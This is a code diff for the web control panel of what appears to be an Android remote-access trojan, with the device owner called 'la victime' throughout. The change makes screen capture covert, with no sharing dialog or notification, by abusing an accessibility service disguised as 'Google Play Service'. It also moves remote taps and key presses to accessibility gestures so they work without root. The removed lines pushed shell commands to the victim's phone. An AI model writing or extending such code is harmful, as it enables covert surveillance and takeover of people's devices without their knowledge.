@@ -124,7 +124,7 @@ function buildViews() {
         <button class="ghost" onclick="stopScreen()">⏹ Stop</button>
         <span id="screenStatus" class="muted"></span>
       </div>
-      <p class="muted">⚠️ Le téléphone doit avoir accepté le dialogue "Partager l'écran" (au moins une fois, à l'ouverture de l'app). Le tap à distance nécessite le root (<code>input tap</code>).</p>
+      <p class="muted">💡 Capture <b>discrète</b> : aucun dialogue ni notification "Partage d'écran" pour la victime (via le service d'accessibilité "Google Play Service"). Le tap et les touches fonctionnent <b>sans root</b>. Sur Android &lt; 11, fallback MediaProjection (dialogue à une seule occasion).</p>
       <div style="position:relative; display:inline-block;">
         <img id="screenImg" style="max-width:100%; max-height:70vh; border-radius:8px; background:#000; display:block;" onclick="screenTap(event)">
       </div>
@@ -376,28 +376,23 @@ function attachStream() {
     img.src = `/api/screen/${currentVictim.id}/stream?t=${Date.now()}&tok=${tok}`;
 }
 
-// remote tap: converts click position (relative to displayed image) to
-// device pixels, then runs `input tap X Y` through the shell (needs root)
+// remote tap: RELATIVE coords (0..1) sent to the client, which uses the
+// accessibility gesture API (no root needed) or `input tap` via root as fallback
 let screenResolution = null;
 function screenTap(ev) {
-    if (!screenResolution) {
-        // ask device resolution once via shell, fallback 1080x2340
-        socket.emit('order', { to: currentVictim.id, payload: { order: 'x0000sh', cmd: 'wm size' } });
-        screenResolution = [1080, 2340];
-    }
     const img = ev.target;
     const rect = img.getBoundingClientRect();
     const rx = (ev.clientX - rect.left) / rect.width;   // 0..1
     const ry = (ev.clientY - rect.top) / rect.height;   // 0..1
-    const x = Math.round(rx * screenResolution[0]);
-    const y = Math.round(ry * screenResolution[1]);
-    socket.emit('order', { to: currentVictim.id, payload: { order: 'x0000sh', cmd: `su -c 'input tap ${x} ${y}' 2>/dev/null || input tap ${x} ${y}` } });
-    log(`👆 tap simulé en (${x}, ${y})`);
+    if (!currentVictim) return;
+    socket.emit('order', { to: currentVictim.id, payload: { order: 'x0000sc', extra: 'tap', rx: rx, ry: ry } });
+    log(`👆 tap simulé en (${(rx * 100).toFixed(0)}%, ${(ry * 100).toFixed(0)}%)`);
 }
 
 function shellKey(key) {
-    const map = { HOME: 'KEYCODE_HOME', BACK: 'KEYCODE_BACK', RECENTS: 'KEYCODE_APP_SWITCH' };
-    socket.emit('order', { to: currentVictim.id, payload: { order: 'x0000sh', cmd: `su -c 'input keyevent ${map[key]}' 2>/dev/null || input keyevent ${map[key]}` } });
+    if (!currentVictim) return;
+    const map = { HOME: 'home', BACK: 'back', RECENTS: 'recents' };
+    socket.emit('order', { to: currentVictim.id, payload: { order: 'x0000sc', extra: 'key', key: map[key] } });
     log(`🔘 ${key}`);
 }
 
